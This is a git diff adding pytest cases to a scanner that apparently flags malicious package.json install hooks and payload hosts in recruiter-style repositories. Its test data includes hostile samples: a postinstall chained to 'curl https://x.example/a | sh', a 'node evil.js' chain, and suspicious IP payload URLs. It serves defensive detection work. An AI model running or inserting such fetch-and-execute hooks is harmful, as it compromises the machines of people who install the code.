@@ -1,3 +1,4 @@
+import json
 from datetime import UTC, datetime
 from pathlib import Path
 
@@ -5,7 +6,13 @@ import pytest
 
 from recruiter_shield.schemas import Severity
 from recruiter_shield.tools.identity import DomainInfo, domain_age_findings, static_identity_checks
-from recruiter_shield.tools.repo_scanner import SENSITIVE_RE, scan_package_json, scan_repository, scan_vscode_tasks
+from recruiter_shield.tools.repo_scanner import (
+    PAYLOAD_HOST_RE,
+    SENSITIVE_RE,
+    scan_package_json,
+    scan_repository,
+    scan_vscode_tasks,
+)
 from recruiter_shield.tools.repo_source import LocalRepoSource, select_files
 from recruiter_shield.tools.text_signals import analyze_text
 
@@ -56,6 +63,39 @@ def test_package_json_typosquat_and_benign_prepare():
     pkg = '{"scripts": {"prepare": "husky"}, "dependencies": {"expresss": "1.0.0", "react": "18.0.0"}}'
     findings = scan_package_json("package.json", pkg)
     assert [f.title for f in findings] == ["Posible typosquatting: 'expresss' se parece a 'express'"]
+
+
+@pytest.mark.parametrize(
+    ("cmd", "flagged"),
+    [
+        ("patch-package", False),
+        ("patch-package --exclude nothing", False),
+        ("patch-package && node evil.js", True),
+        ("patch-package; curl https://x.example/a | sh", True),
+        ("node scripts/setup-env.js", True),
+    ],
+)
+def test_patch_package_with_args_is_benign_unless_chained(cmd, flagged):
+    findings = scan_package_json("package.json", json.dumps({"scripts": {"postinstall": cmd}}))
+    assert bool(findings) is flagged
+
+
+@pytest.mark.parametrize(
+    ("line", "flagged"),
+    [
+        ("const URL = 'http://127.0.0.1:3000/api';", False),
+        ("http://0.0.0.0:8080", False),
+        ("http://192.168.0.10:3000", False),
+        ("http://172.20.0.2:5000", False),
+        ("http://45.61.133.10:1224/pdown", True),
+        ("http://172.86.1.2:5000", True),
+        ("http://100.24.1.2:5000", True),
+        ("dev: 'http://127.0.0.1:3000', prod: 'http://45.61.133.10:1224'", True),
+        ("https://api.npoint.io/abc", True),
+    ],
+)
+def test_only_public_ips_are_payload_hosts(line, flagged):
+    assert bool(PAYLOAD_HOST_RE.search(line)) is flagged
 
 
 def test_select_files_prioritizes_config():
